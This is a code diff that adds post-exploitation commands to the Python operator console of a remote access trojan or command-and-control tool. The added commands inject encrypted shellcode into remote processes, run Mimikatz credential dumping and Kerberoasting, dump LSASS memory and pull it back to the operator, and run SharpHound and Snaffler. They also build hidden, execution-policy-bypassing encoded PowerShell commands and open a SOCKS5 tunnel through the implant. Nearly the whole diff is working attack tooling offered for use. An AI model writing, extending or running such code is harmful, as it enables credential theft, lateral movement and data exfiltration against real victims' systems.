@@ -720,6 +720,413 @@ class RatsMixin:
     def complete_shellcode(self, text, line, begidx, endidx):
         return self._path_complete(text, line, begidx)
 
+    # ── inject (remote process injection) ─────────────────────────────────────
+
+    def do_inject(self, arg):
+        """inject <pid> <shellcode_path> [method]  —  Inject shellcode into a remote process
+
+        Methods:  section_map (default), module_stomp, classic
+        """
+        if not self._need_rat(): return
+        parts = arg.strip().split()
+        if len(parts) < 2:
+            err("Usage: inject <pid> <shellcode_path> [section_map|module_stomp|classic]")
+            return
+
+        pid_str = parts[0]
+        local_path = parts[1]
+        method = parts[2] if len(parts) > 2 else "section_map"
+
+        if method not in ("section_map", "module_stomp", "classic"):
+            err(f"Unknown method '{method}' — use: section_map, module_stomp, classic")
+            return
+
+        try:
+            pid = int(pid_str)
+        except ValueError:
+            err(f"Invalid PID: {pid_str}")
+            return
+
+        path = Path(local_path).expanduser()
+        if not path.exists():
+            err(f"File not found: {path}")
+            return
+
+        import sys as _sys
+        _builder_dir = Path(__file__).parent.parent / "builder"
+        if str(_builder_dir) not in _sys.path:
+            _sys.path.insert(0, str(_builder_dir))
+        try:
+            from bab.config import load_config as load_build_cfg
+            from bab.build  import patch_donut_bytes
+            from Crypto.Cipher import AES
+            from Crypto.Util.Padding import pad as pkcs7_pad
+        except ImportError as e:
+            err(f"Missing dependency: {e}  —  run: pip install pycryptodome")
+            return
+
+        build_cfg = load_build_cfg()
+        key = build_cfg["key"].encode().ljust(32, b'\x00')[:32]
+        iv  = build_cfg["iv"].encode().ljust(16, b'\x00')[:16]
+        raw = patch_donut_bytes(path.read_bytes())
+        enc = AES.new(key, AES.MODE_CBC, iv).encrypt(pkcs7_pad(raw, AES.block_size))
+        payload = base64.b64encode(enc).decode()
+
+        s, url = self._session()
+        if not s: return
+        module_id = self._find_module_by_type(s, url, "process_inject")
+        if not module_id: return
+
+        info(f"Inject: {method} → PID {pid}  ({len(raw):,} bytes → {len(enc):,} bytes encrypted)")
+        task_id, output = self._dispatch_task(
+            s, url, module_id,
+            {"method": method, "pid": str(pid), "payload": payload},
+            wait=True, timeout=30,
+        )
+        if task_id is None: return
+        if output:
+            ok(f"Inject complete  {grey(task_id)}")
+            print(output)
+        else:
+            ok(f"Inject dispatched  {grey(task_id)}")
+            info(f"Check result:  output {task_id}")
+
+    def complete_inject(self, text, line, begidx, endidx):
+        parts = line.split()
+        if len(parts) <= 2 or (len(parts) == 2 and not line.endswith(' ')):
+            return []
+        if (len(parts) == 3 and not line.endswith(' ')) or (len(parts) == 2 and line.endswith(' ')):
+            return self._path_complete(text, line, begidx)
+        methods = ['section_map', 'module_stomp', 'classic']
+        return [m for m in methods if m.startswith(text)]
+
+    # ── bof (inline BOF execution) ────────────────────────────────────────────
+
+    def do_bof(self, arg):
+        """bof <local_path.o>  —  Pack, encrypt, and execute a BOF inline on the rat"""
+        if not self._need_rat(): return
+        local_path = arg.strip()
+        if not local_path:
+            err("Usage: bof <local_path.o>")
+            info("Compiles a COFF .o (BOF) into an encrypted bundle and dispatches it inline.")
+            return
+        path = Path(local_path).expanduser()
+        if not path.exists():
+            err(f"File not found: {path}")
+            return
+
+        import sys as _sys
+        _builder_dir = Path(__file__).parent.parent / "builder"
+        if str(_builder_dir) not in _sys.path:
+            _sys.path.insert(0, str(_builder_dir))
+        try:
+            from bab.config import load_config as load_build_cfg
+            from bab.bof    import pack_and_encrypt
+        except ImportError as e:
+            err(f"Missing dependency: {e}")
+            return
+
+        build_cfg = load_build_cfg()
+        ciphertext = pack_and_encrypt(path, None, build_cfg)
+        if ciphertext is None:
+            return
+        payload = base64.b64encode(ciphertext).decode()
+
+        s, url = self._session()
+        if not s: return
+        module_id = self._find_module_by_type(s, url, "bof_inline")
+        if not module_id:
+            err("bof_inline module not found — check modules are loaded")
+            return
+
+        info(f"BOF: {path.name}  →  {len(ciphertext):,} bytes AES-256-CBC encrypted")
+        task_id, output = self._dispatch_task(s, url, module_id, {"payload": payload}, wait=True)
+        if task_id is None: return
+        ok(f"BOF complete  {grey(task_id)}")
+        if output:
+            print(output)
+
+    def complete_bof(self, text, line, begidx, endidx):
+        return self._path_complete(text, line, begidx)
+
+    # ── PowerShell post-ex helpers ─────────────────────────────────────────────
+
+    def _ps_tools_dir(self):
+        """Return Path to bundled PS1 tools directory."""
+        return Path(__file__).parent.parent / "code_snippets" / "tools" / "original" / "pwsh"
+
+    def _encode_ps(self, ps1_path, invocation):
+        """Read a PS1 file, append invocation, and return the full powershell -EncodedCommand string."""
+        content  = Path(ps1_path).read_text(encoding="utf-8", errors="replace")
+        script   = content + "\n" + invocation
+        enc_cmd  = base64.b64encode(script.encode("utf-16-le")).decode()
+        return f"powershell -w hidden -ep bypass -EncodedCommand {enc_cmd}"
+
+    def _dispatch_ps(self, s, url, task_type, command, timeout=120):
+        """Dispatch a PS task and wait for output. Returns output string or None."""
+        module_id = self._find_module_by_type(s, url, task_type)
+        if not module_id: return None
+        task_id, output = self._dispatch_task(s, url, module_id, {"command": command}, timeout=timeout)
+        if task_id is None: return None
+        return output
+
+    # ── mimikatz ──────────────────────────────────────────────────────────────
+
+    def do_mimikatz(self, arg):
+        """mimikatz  —  Run Invoke-Mimikatz -DumpCreds in-memory on active rat"""
+        if not self._need_rat(): return
+        ps1 = self._ps_tools_dir() / "Invoke-Mimikatz.ps1"
+        if not ps1.exists():
+            err(f"PS1 not found: {ps1}")
+            return
+        command = self._encode_ps(ps1, "Invoke-Mimikatz -DumpCreds")
+        s, url = self._session()
+        if not s: return
+        info("Dispatching Invoke-Mimikatz -DumpCreds …")
+        output = self._dispatch_ps(s, url, "ps_mimikatz", command, timeout=120)
+        if output is not None:
+            ok("Mimikatz complete")
+            print_output(output)
+        else:
+            warn("Timed out — task still running, check: tasks")
+
+    # ── kerberoast ────────────────────────────────────────────────────────────
+
+    def do_kerberoast(self, arg):
+        """kerberoast [-d <domain>] [-u <user>]  —  Run Invoke-Kerberoast in-memory (Hashcat format)"""
+        if not self._need_rat(): return
+        ps1 = self._ps_tools_dir() / "Invoke-Kerberoast.ps1"
+        if not ps1.exists():
+            err(f"PS1 not found: {ps1}")
+            return
+
+        try:
+            parts = shlex.split(arg)
+        except ValueError as e:
+            err(f"Parse error: {e}")
+            return
+
+        domain = user = None
+        i = 0
+        while i < len(parts):
+            if parts[i] in ("-d", "--domain") and i + 1 < len(parts):
+                domain = parts[i + 1]; i += 2
+            elif parts[i] in ("-u", "--user") and i + 1 < len(parts):
+                user = parts[i + 1]; i += 2
+            else:
+                i += 1
+
+        invoke = "Invoke-Kerberoast -OutputFormat Hashcat"
+        if domain: invoke += f" -Domain {domain}"
+        if user:   invoke += f" -Identity {user}"
+        invoke += " | fl"
+
+        command = self._encode_ps(ps1, invoke)
+        s, url = self._session()
+        if not s: return
+        info(f"Dispatching Invoke-Kerberoast …")
+        output = self._dispatch_ps(s, url, "ps_kerberoast", command, timeout=120)
+        if output is not None:
+            ok("Kerberoast complete")
+            print_output(output)
+        else:
+            warn("Timed out — task still running, check: tasks")
+
+    # ── lsass_dump ────────────────────────────────────────────────────────────
+
+    def do_lsass_dump(self, arg):
+        """lsass_dump [<local_save_path>]  —  Dump LSASS to minidump and auto-download"""
+        if not self._need_rat(): return
+        ps1 = self._ps_tools_dir() / "Out-MiniDump.ps1"
+        if not ps1.exists():
+            err(f"PS1 not found: {ps1}")
+            return
+
+        local_path = arg.strip() or "lsass.dmp"
+        remote_tmp = r"C:\Windows\Temp\lsass.dmp"
+
+        invoke  = f'Out-Minidump -Process (Get-Process lsass) -Path "{remote_tmp}"'
+        command = self._encode_ps(ps1, invoke)
+
+        s, url = self._session()
+        if not s: return
+        info(f"Dumping LSASS → {remote_tmp} …")
+        output = self._dispatch_ps(s, url, "ps_lsass_dump", command, timeout=180)
+        if output is None:
+            warn("Timed out waiting for dump — check: tasks")
+            return
+        print_output(output)
+
+        # Auto-download the dmp
+        dl_module = self._find_module_by_type(s, url, "download", title="Download")
+        if not dl_module:
+            warn("Download module not found — retrieve manually: download \"C:\\Windows\\Temp\\lsass.dmp\" " + local_path)
+            return
+        info(f"Downloading {remote_tmp} → {local_path} …")
+        _, dl_out = self._dispatch_task(s, url, dl_module,
+                                         {"remote_path": remote_tmp, "local_path": local_path},
+                                         timeout=120)
+        if dl_out is not None:
+            ok(f"Saved: {local_path}")
+        else:
+            warn(f"Download timed out — run:  download \"{remote_tmp}\" {local_path}")
+
+    # ── sharphound ────────────────────────────────────────────────────────────
+
+    def do_sharphound(self, arg):
+        """sharphound [All|DCOnly|...]  —  Run SharpHound in-memory and auto-download zip"""
+        if not self._need_rat(): return
+        ps1 = self._ps_tools_dir() / "Sharphound.ps1"
+        if not ps1.exists():
+            err(f"PS1 not found: {ps1}")
+            return
+
+        method     = arg.strip() or "All"
+        remote_dir = r"C:\Windows\Temp"
+        zip_name   = "bhdata.zip"
+        remote_zip = remote_dir + "\\" + zip_name
+        local_zip  = zip_name
+
+        invoke  = (f'Invoke-BloodHound -CollectionMethod {method} '
+                   f'-OutputDirectory "{remote_dir}" -ZipFileName "{zip_name}"')
+        command = self._encode_ps(ps1, invoke)
+
+        s, url = self._session()
+        if not s: return
+        info(f"Running SharpHound (CollectionMethod={method}) …")
+        output = self._dispatch_ps(s, url, "ps_sharphound", command, timeout=300)
+        if output is None:
+            warn("Timed out waiting for SharpHound — check: tasks")
+            return
+        print_output(output)
+
+        dl_module = self._find_module_by_type(s, url, "download", title="Download")
+        if not dl_module:
+            warn(f"Download module not found — retrieve manually: download \"{remote_zip}\" {local_zip}")
+            return
+        info(f"Downloading {remote_zip} → {local_zip} …")
+        _, dl_out = self._dispatch_task(s, url, dl_module,
+                                         {"remote_path": remote_zip, "local_path": local_zip},
+                                         timeout=120)
+        if dl_out is not None:
+            ok(f"Saved: {local_zip}")
+        else:
+            warn(f"Download timed out — run:  download \"{remote_zip}\" {local_zip}")
+
+    # ── snaffler ──────────────────────────────────────────────────────────────
+
+    def do_snaffler(self, arg):
+        """snaffler [<remote_drop_path>]  —  Upload Snaffler.exe, run it, download output"""
+        if not self._need_rat(): return
+        exe_path = Path(__file__).parent.parent / "code_snippets" / "tools" / "original" / "exe" / "Snaffler.exe"
+        if not exe_path.exists():
+            err(f"Snaffler.exe not found: {exe_path}")
+            return
+
+        remote_exe    = arg.strip() or r"C:\Windows\Temp\Snaffler.exe"
+        remote_out    = remote_exe.replace(".exe", "_out.txt")
+        local_out     = "snaffler_out.txt"
+
+        s, url = self._session()
+        if not s: return
+
+        # 1. Upload
+        ul_module = self._find_module_by_type(s, url, "upload", title="Upload")
+        if not ul_module: return
+        info(f"Uploading Snaffler.exe → {remote_exe} …")
+        _, ul_out = self._dispatch_task(s, url, ul_module,
+                                         {"local_path": str(exe_path), "remote_path": remote_exe},
+                                         timeout=120)
+        if ul_out is None:
+            warn("Upload timed out")
+            return
+        ok("Uploaded")
+
+        # 2. Run
+        shell_module = self._find_shell_module(s, url)
+        if not shell_module: return
+        run_cmd  = f'"{remote_exe}" -s -o "{remote_out}"'
+        info(f"Running Snaffler … (output → {remote_out})")
+        run_out = self._dispatch_and_wait(s, url, shell_module, run_cmd, timeout=300)
+        if run_out is not None:
+            print_output(run_out)
+
+        # 3. Download
+        dl_module = self._find_module_by_type(s, url, "download", title="Download")
+        if not dl_module:
+            warn(f"Download module not found — run:  download \"{remote_out}\" {local_out}")
+            return
+        info(f"Downloading {remote_out} → {local_out} …")
+        _, dl_out = self._dispatch_task(s, url, dl_module,
+                                         {"remote_path": remote_out, "local_path": local_out},
+                                         timeout=120)
+        if dl_out is not None:
+            ok(f"Saved: {local_out}")
+        else:
+            warn(f"Download timed out — run:  download \"{remote_out}\" {local_out}")
+
+    def complete_snaffler(self, text, line, begidx, endidx):
+        return self._path_complete(text, line, begidx)
+
+    # ── portscan ──────────────────────────────────────────────────────────────
+
+    def do_portscan(self, arg):
+        """portscan <hosts> <ports>  —  Run Invoke-Portscan in-memory on active rat"""
+        if not self._need_rat(): return
+        ps1 = self._ps_tools_dir() / "Invoke-Portscan.ps1"
+        if not ps1.exists():
+            err(f"PS1 not found: {ps1}")
+            return
+
+        try:
+            parts = shlex.split(arg)
+        except ValueError as e:
+            err(f"Parse error: {e}")
+            return
+
+        if len(parts) < 2:
+            err("Usage: portscan <hosts> <ports>")
+            info('  portscan "192.168.1.0/24" "22,80,443,445,3389"')
+            info('  portscan "10.0.0.1-10" "1-1024"')
+            return
+
+        hosts, ports = parts[0], parts[1]
+        invoke  = f'Invoke-Portscan -Hosts "{hosts}" -Ports "{ports}" | Select-Object -ExpandProperty openPorts'
+        command = self._encode_ps(ps1, invoke)
+
+        s, url = self._session()
+        if not s: return
+        info(f"Port scanning {hosts} : {ports} …")
+        output = self._dispatch_ps(s, url, "ps_portscan", command, timeout=300)
+        if output is not None:
+            ok("Portscan complete")
+            print_output(output)
+        else:
+            warn("Timed out — task still running, check: tasks")
+
+    # ── powerupsql ────────────────────────────────────────────────────────────
+
+    def do_powerupsql(self, arg):
+        """powerupsql  —  Run PowerUpSQL domain SQL instance discovery in-memory"""
+        if not self._need_rat(): return
+        ps1 = self._ps_tools_dir() / "PowerUpSQL.ps1"
+        if not ps1.exists():
+            err(f"PS1 not found: {ps1}")
+            return
+
+        invoke  = "Get-SQLInstanceDomain | Get-SQLServerInfo -Verbose"
+        command = self._encode_ps(ps1, invoke)
+
+        s, url = self._session()
+        if not s: return
+        info("Running PowerUpSQL discovery …")
+        output = self._dispatch_ps(s, url, "ps_powerupsql", command, timeout=180)
+        if output is not None:
+            ok("PowerUpSQL complete")
+            print_output(output)
+        else:
+            warn("Timed out — task still running, check: tasks")
+
     # ── upload ────────────────────────────────────────────────────────────────
 
     def do_upload(self, arg):
@@ -753,3 +1160,63 @@ class RatsMixin:
             ok(output)
         else:
             warn(f"No response — run:  output {task_id}")
+
+    # ── SOCKS5 proxy ─────────────────────────────────────────────────────────
+
+    def do_socks5(self, arg):
+        """socks5 start [port] | stop | status  —  SOCKS5 tunnel through implant"""
+        parts = arg.split()
+        sub = parts[0] if parts else 'help'
+
+        if sub == 'start':
+            if not self._need_rat(): return
+            port = parts[1] if len(parts) > 1 else '1080'
+            s, url = self._session()
+            if not s: return
+            module_id = self._find_module_by_type(s, url, "socks5_proxy")
+            if not module_id:
+                err("socks5_proxy module not loaded — restart the server")
+                return
+            task_id, _ = self._dispatch_task(
+                s, url, module_id, {"port": port}, wait=False)
+            if task_id is None: return
+            self._socks5_task_id = task_id
+            self._socks5_port = int(port)
+            ok(f"SOCKS5 proxy starting on 127.0.0.1:{port}")
+            info(f"Configure proxychains:  socks5 127.0.0.1 {port}")
+            info(f"Task: {task_id}")
+            warn("Implant is single-threaded — stop proxy before issuing other commands")
+
+        elif sub == 'stop':
+            task_id = getattr(self, '_socks5_task_id', None)
+            if not task_id:
+                err("No active SOCKS5 proxy tracked in this session")
+                return
+            s, url = self._session()
+            if not s: return
+            resp = s.post(f"{url}/api/tasks/{task_id}/stop")
+            if resp.ok:
+                msg = resp.text.strip()
+                if msg == 'cancelled':
+                    ok("SOCKS5 task cancelled (implant hadn't picked it up yet)")
+                else:
+                    ok("SOCKS5 proxy stopped")
+                self._socks5_task_id = None
+                self._socks5_port = None
+            else:
+                warn(f"Stop returned {resp.status_code}: {resp.text}")
+                info("The implant may not have picked up the task yet — try again in a few seconds")
+
+        elif sub == 'status':
+            task_id = getattr(self, '_socks5_task_id', None)
+            if task_id:
+                ok(f"SOCKS5 proxy active  (task: {task_id})")
+            else:
+                info("No active SOCKS5 proxy in this session")
+
+        else:
+            info("Usage:  socks5 start [port]  |  socks5 stop  |  socks5 status")
+
+    def complete_socks5(self, text, line, begidx, endidx):
+        subs = ['start', 'stop', 'status']
+        return [s for s in subs if s.startswith(text)]
